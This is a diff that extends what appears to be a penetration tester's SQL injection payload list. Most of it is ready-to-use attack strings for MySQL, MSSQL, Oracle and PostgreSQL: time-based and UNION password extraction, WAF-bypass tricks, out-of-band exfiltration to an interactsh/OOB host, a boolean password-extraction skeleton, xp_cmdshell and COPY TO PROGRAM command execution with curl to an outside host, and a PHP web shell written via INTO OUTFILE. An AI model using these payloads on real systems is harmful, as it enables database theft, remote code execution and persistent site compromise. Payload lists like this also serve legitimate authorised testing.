@@ -85,3 +85,36 @@ Cookie: session=1' OR SLEEP(5)--
 # ── GraphQL SQLi ──────────────────────────────────────────────────────────────
 {"query": "{ user(id: \"1' OR SLEEP(5)--\") { name email } }"}
 {"query": "{ user(name: \"admin' UNION SELECT null,username,password FROM users--\") { id } }"}
+
+# ── Modern additions (2020-2026) ─────────────────────────────────────────────
+# JSON-based SQLi (bypasses WAFs that don't parse JSON operators) — MySQL/PG/MSSQL
+# e.g. 1'||JSON_EXTRACT('{"a":1}','$.a')||'    and JSON path abuse in filter params.
+# Keyword-splitting a WAF doesn't reassemble from JSON: {"id":"1 UNION/*\u0000*/SELECT..."}
+
+# Injection in non-WHERE positions (often missed)
+# ORDER BY (can't use OR/UNION): 1,(CASE WHEN (1=1) THEN name ELSE id END)
+1 ASC, (SELECT CASE WHEN (1=1) THEN 1 ELSE 1/0 END)       # error-oracle in ORDER BY
+# LIMIT (MySQL < 5.6): ... LIMIT 1,1 PROCEDURE ANALYSE(EXTRACTVALUE(1,CONCAT(0x7e,VERSION())),1)
+# column/table name position, GROUP BY, INTO OUTFILE (file write when FILE priv).
+
+# Out-of-band (OOB) exfiltration — confirm blind without timing
+# MySQL (Windows, UNC): ' AND LOAD_FILE(CONCAT('\\\\',(SELECT version()),'.OOB.interactsh.com\\x'))-- 
+# MSSQL: '; EXEC master..xp_dirtree '\\'+(SELECT TOP 1 name FROM sysdatabases)+'.OOB\x'-- 
+# Oracle: ' AND (SELECT UTL_INADDR.GET_HOST_ADDRESS((SELECT user FROM dual)||'.OOB'))IS NOT NULL-- 
+# Oracle (no UTL_INADDR): UTL_HTTP.REQUEST / HTTPURITYPE / dbms_xdb.
+# PostgreSQL: COPY (SELECT ...) TO PROGRAM / dblink to attacker host.
+
+# Boolean char-extraction skeleton (for a confirmed blind true/false oracle)
+' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>64-- 
+# binary-search each position; automate with sqlmap/ghauri rather than by hand.
+
+# Stacked queries / RCE escalation (where the driver allows ;)
+'; EXEC xp_cmdshell 'whoami'--                         # MSSQL (if xp_cmdshell enabled)
+'; COPY (SELECT '') TO PROGRAM 'curl http://OOB/'--    # PostgreSQL
+' UNION SELECT '<?php system($_GET[c]);?>' INTO OUTFILE '/var/www/html/s.php'--  # MySQL FILE priv
+
+# Second-order & client-side notes
+# - Stored value re-used in a later query (register name=admin'-- then trigger).
+# - ORM leakage / NoSQL: see idor_bola.txt and the NoSQL section above.
+# Tooling: sqlmap (--level 5 --risk 3, --os-shell), ghauri (fast blind), and always
+# confirm time-based with n>=10 interleaved trials (see ARSENAL discipline section).
